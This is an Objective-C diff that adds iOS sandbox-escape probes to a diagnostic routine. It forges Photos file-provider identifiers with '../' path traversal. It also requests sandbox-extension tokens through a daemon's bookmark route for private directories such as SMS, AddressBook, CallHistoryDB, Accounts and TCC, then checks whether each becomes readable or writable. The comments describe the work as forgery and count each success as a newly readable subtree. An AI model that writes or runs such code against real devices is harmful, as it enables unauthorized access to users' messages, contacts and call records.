@@ -3352,6 +3352,14 @@ NSDictionary *hd_diag(void) {
                                   @"com.apple.CloudDocs.MobileDocumentsFileProvider", @"", item),
                                              recType)]];
         }
+        // PhotosFS allowed Containers wholesale, so ask whether it also owns specific
+        // Library subdirectories even though the Library root kills it.
+        for (NSString *sub in @[@"Library/Caches", @"Library/Preferences", @"Library/Keyboard"]) {
+            [lines addObject:[NSString stringWithFormat:@"forge photos %@ — %@", sub,
+                              FidProbeLine(bm, FPIDMake(blob,
+                                  @"com.apple.mobileslideshow.PhotosFileProvider", @"",
+                                  [@"../../../../../" stringByAppendingString:sub]), recType)]];
+        }
         // Home and Library-via-Media were answered on 15.8.4: both kill the provider, so
         // they are not repeated here.
     }
@@ -3360,6 +3368,38 @@ NSDictionary *hd_diag(void) {
     [lines addObject:[NSString stringWithFormat:@"grant Mobile Documents ok=%@ route=%@ stage=%@ error=%@",
                       grant[@"ok"], grant[@"route"] ?: @"-", grant[@"stage"] ?: @"-",
                       grant[@"error"] ?: @"-"]];
+
+    // The daemon's plain bookmark route minted a scope for Library/Mobile Documents
+    // (that is why the grant above says "already"), so its sandbox is not blind to
+    // Library. Ask for the other Library subdirectories the same way. Plain only: the
+    // Photos/fid attempts kill the daemon, and each success here is a new readable
+    // subtree without any forgery at all.
+    for (NSString *sub in @[@"Library", @"Library/Caches", @"Library/Preferences",
+                            @"Library/Logs", @"Library/Keyboard", @"Library/SMS",
+                            @"Library/AddressBook", @"Library/CallHistoryDB",
+                            @"Library/Accounts", @"Library/CoreDuet", @"Library/TCC",
+                            @"Library/Agent", @"Library/Assistant",
+                            @"Library/UserNotifications", @"Library/Biome",
+                            @"Library/FrontBoard"]) {
+        NSString *p = [@"/private/var/mobile/" stringByAppendingString:sub];
+        NSData *pbm = BookmarkFor(p, NULL);
+        if (!pbm.length) {
+            [lines addObject:[NSString stringWithFormat:@"plain %@ — no bookmark", sub]];
+            continue;
+        }
+        NSString *u = nil, *err = nil;
+        NSData *scope = nil;
+        if (!HDResolveBookmark(pbm, &u, &scope, 3.0, &err)) {
+            [lines addObject:[NSString stringWithFormat:@"plain %@ — %@", sub, err ?: @"refused"]];
+            continue;
+        }
+        if (scope.length) ConsumeScope(scope);
+        NSDictionary *st = hd_status(p);
+        [lines addObject:[NSString stringWithFormat:
+            @"plain %@ — ok token %luB url %@ | readable=%@ writable=%@ listable=%@",
+            sub, (unsigned long)scope.length, u ?: @"?",
+            st[@"readable"], st[@"writable"], st[@"listable"]]];
+    }
 
     NSArray<NSString *> *roots = @[
         @"/private/var/mobile/Media",
